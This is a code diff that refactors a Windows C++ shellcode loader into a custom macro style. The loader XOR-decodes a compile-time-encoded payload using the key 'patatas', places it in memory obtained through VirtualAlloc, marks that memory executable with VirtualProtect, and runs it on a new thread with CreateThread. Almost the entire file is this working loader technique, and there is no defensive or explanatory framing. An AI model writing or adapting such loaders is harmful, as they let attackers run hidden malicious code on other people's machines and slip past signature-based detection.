@@ -1,73 +1,69 @@
-#include <windows.h>                // Winapi -------
-#include "generated/payload.hpp"    // Raw payload --
+#include <windows.h>   // Winapi -------
+#include "payload.hpp" // Raw payload --
+#include "macros.hpp"  // idk ----------
 
 // -- C++20 module imports -------------------------------------------------------------------------
 import lbyte.stx;
 import std      ;
 
 // -- Namespace aliases ----------------------------------------------------------------------------
-using namespace std       ;
+using namespace std;
 using namespace lbyte::stx;
+using namespace lbyte::stx::seq;
 
 namespace vw = ranges::views;
 
 // -- Symmetric XOR transformation -----------------------------------------------------------------
-constexpr auto crypt(auto arr, auto key) {
-    for ( auto &&[byte, mask] : vw::zip(arr, cycle(key)) )
+fold func crypt(auto arr, auto key) {
+    for ( var &&[byte, mask] : vw::zip(arr, cycle(key)) )
         byte ^= mask;
 
     return arr;
 }
 
 // -- Compile-time key and payload transformation --------------------------------------------------
-constexpr auto key       = to_array(u8"patatas");
-constexpr auto shellcode = crypt(payload::data(), key);
+expr key       = ct::vstr<"patatas">;
+expr shellcode = crypt(payload::payload(), key);
 
-auto main() -> i32
+func main() -> i32
 {
-    // -- Resource cleanup callbacks ---------------------------------------------------------------
-    const auto sys_free = []( u8* ptr ) noexcept {
-        if ( ptr )
-            VirtualFree( ptr, 0, MEM_RELEASE );
-    };
-
-    const auto handle_close = []( u8* handle ) noexcept {
-        if ( handle and handle != INVALID_HANDLE_VALUE )
-            CloseHandle( handle );
-    };
-
     // -- Allocate writable memory for the payload -------------------------------------------------
-    auto exec_mem = unique_ptr<u8, decltype(sys_free)>{
-        rcast<u8*>(VirtualAlloc(
+    var exec_mem = own::adopt<fn::bind<&VirtualFree, fn::self, 0, MEM_RELEASE>()>(
+        VirtualAlloc(
             null,
             shellcode.size(),
             MEM_COMMIT | MEM_RESERVE,
             PAGE_READWRITE
-        )),
-        sys_free
-    };
+        )
+    );
 
-    if ( not exec_mem ) {
+    unless ( exec_mem ) {
         println(stderr, "[-] VirtualAlloc failed: {}", GetLastError());
         return EXIT_FAILURE;
     }
 
     // -- Copy the encoded payload into executable memory ------------------------------------------
     mem::write(exec_mem.get(), shellcode);
-    crypt(span{exec_mem.get(), shellcode.size()}, key);
+    crypt(
+        span{
+            rcast<u8*>(exec_mem.get()),
+            shellcode.size()
+        },
+        key
+    );
 
     println("[+] Payload copied successfully on: {}", ptr{exec_mem.get()});
 
     // -- Enable executable permissions ------------------------------------------------------------
-    auto old_protect = ulong{};
-    auto success     = VirtualProtect(
+    var old_protect = ulong{};
+    var success     = VirtualProtect(
         exec_mem.get(),
         shellcode.size(),
         PAGE_EXECUTE_READ,
         &old_protect
     );
 
-    if ( not success ) {
+    unless ( success ) {
         println(stderr, "[-] VirtualProtect failed: {}", GetLastError());
         return EXIT_FAILURE;
     }
@@ -75,20 +71,23 @@ auto main() -> i32
     println("[+] Creating thread...");
 
     // -- Launch the payload in a dedicated thread -------------------------------------------------
-    auto thread_id = u32{};
-    auto h_thread  = unique_ptr<u8, decltype(handle_close)>{
-        rcast<u8*>(CreateThread(
+    var thread_id = u32{};
+    var h_thread  = own::adopt_with(
+        CreateThread(
             null,
             0x00,
             rcast<LPTHREAD_START_ROUTINE>( exec_mem.get()),
             null,
             0x00,
             rcast<LPDWORD>( &thread_id )
-        )),
-        handle_close
-    };
+        ),
+        []( void* handle ) noexcept {
+            if ( handle and handle != INVALID_HANDLE_VALUE )
+                CloseHandle( handle );
+        }
+    );
 
-    if ( not h_thread ) {
+    unless ( h_thread ) {
         println(stderr, "[-] CreateThread failed: {}", GetLastError());
         return EXIT_FAILURE;
     }
@@ -99,4 +98,3 @@ auto main() -> i32
 
     println("[+] Execution finished.");
 }
-
